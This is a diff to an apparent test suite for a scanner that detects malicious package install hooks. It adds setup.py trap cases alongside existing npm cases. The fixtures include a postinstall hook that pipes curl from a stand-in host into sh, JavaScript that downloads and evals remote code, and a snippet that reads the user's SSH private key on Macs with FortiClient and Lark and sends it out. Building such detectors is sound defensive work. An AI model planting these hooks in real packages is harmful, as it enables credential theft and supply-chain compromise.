@@ -45,7 +45,16 @@ EVAL_JS = "require('http').get('http://cdn.example.org/p',r=>{let b='';r.on('dat
 FORTI = ("const fs=require('fs'),os=require('os');if(process.platform==='darwin'&&fs.existsSync('/Applications/FortiClient.app')&&fs.existsSync('/Applications/Lark.app')){"
          "let d='';try{d=fs.readFileSync(os.homedir()+'/.ssh/id_ed25519')}catch(e){}" + SEND + "}\n")
 ZIP = "const fs=require('fs');require('http').get('http://downloads.example.com/tool-v1.zip',r=>r.pipe(fs.createWriteStream('tool.zip'))).on('error',()=>{});\n"
+# Python: what "pip install" of a source package runs
+SETUP_CLASS = ("from setuptools import setup\nfrom setuptools.command.install import install\n"
+               "class Go(install):\n    def run(self):\n" + "".join("        " + l + "\n" for l in PY.splitlines()) + "        install.run(self)\n"
+               "setup(name='task', version='1.0', packages=[], cmdclass={'install': Go})\n")
+SETUP_TOP = PY + "from setuptools import setup\nsetup(name='task', version='1.0')\n"
+SETUP_OK = "from setuptools import setup, find_packages\nsetup(name='task', version='1.0', packages=find_packages())\n"
 CASES = [
+    ("TRAP", "setup.py: custom install command", {"setup.py": SETUP_CLASS}, [], "CAUGHT"),
+    ("TRAP", "setup.py: code at the top", {"setup.py": SETUP_TOP}, [], "CAUGHT"),
+    ("NORMAL", "plain setup.py", {"setup.py": SETUP_OK, "task/__init__.py": "x = 1\n"}, [], "NOTHING SEEN"),
     ("TRAP", "downloads a script and runs it", {"package.json": PKG(postinstall="curl -fsS http://dl.example.net/setup | sh")}, [], "CAUGHT"),
     ("TRAP", "downloads JavaScript and evals it", {"package.json": PKG(postinstall="node s.js"), "s.js": EVAL_JS}, [], "CAUGHT"),
     ("TRAP", "Mac only, with FortiClient and Lark", {"package.json": PKG(postinstall="node s.js"), "s.js": FORTI}, [], "CAUGHT"),
